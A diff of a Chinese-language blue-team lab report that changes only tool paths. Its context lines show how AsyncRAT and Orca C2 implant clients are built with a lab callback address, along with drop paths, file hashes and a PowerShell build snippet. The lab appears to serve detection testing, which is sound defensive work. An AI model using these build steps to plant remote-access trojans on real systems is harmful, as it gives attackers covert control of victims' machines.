@@ -9,7 +9,7 @@
 
 | | 常规 C2 | 高隐蔽（内存型）C2 |
 |---|---|---|
-| 框架 | AsyncRAT 0.5.8（`D:\AsyncRAT`，Builder 生成客户端） | Orca C2（`D:\orca`，Electron + WebSocket 植入） |
+| 框架 | AsyncRAT 0.5.8（`C:\lab\AsyncRAT`，Builder 生成客户端） | Orca C2（`C:\lab\orca`，Electron + WebSocket 植入） |
 | 构建 | Builder：IP `10.0.2.2`、端口 `6606` → `AsyncClient.exe`（46,080 B） | `node utils/builder.js BlueTeamLab` + `ORCA_GATEWAY=ws://10.0.2.2:3010` → 便携 exe（76.8 MB） |
 | 投放路径 | `C:\Users\bt\Downloads\asyncrat_client.exe` | `C:\Users\bt\Downloads\BlueTeamLab.exe`（运行时自解压到 `%TEMP%\<rand>\`） |
 | SHA-256 | `d498617c192b7aa0ac62dcb3fef36dfd1741cd68f04eb02552f4814f4d62c114` | `195cb66dd584121d080d3c99c43a7a9db35a19981c416dba2f5cf6ed5e89281d` |
@@ -92,7 +92,7 @@ VM 内无 llama-server，`LLM=False`、`通知=False`；`verdict/severity/告警
 ```powershell
 # 1) orca 构建（宿主）
 $env:ORCA_GATEWAY = "ws://10.0.2.2:3010"
-node D:\orca\utils\builder.js BlueTeamLab            # -> D:\orca\builds\BlueTeamLab\BlueTeamLab.exe
+node C:\lab\orca\utils\builder.js BlueTeamLab            # -> C:\lab\orca\builds\BlueTeamLab\BlueTeamLab.exe
 
 # 2) AsyncRAT 构建（在 VM 内跑 Builder GUI，UIA 自动化完成）
 #    C:\bt\lab\AsyncRAT\AsyncRAT.exe -> Start AsyncRAT -> Clients 右键 BUILDER
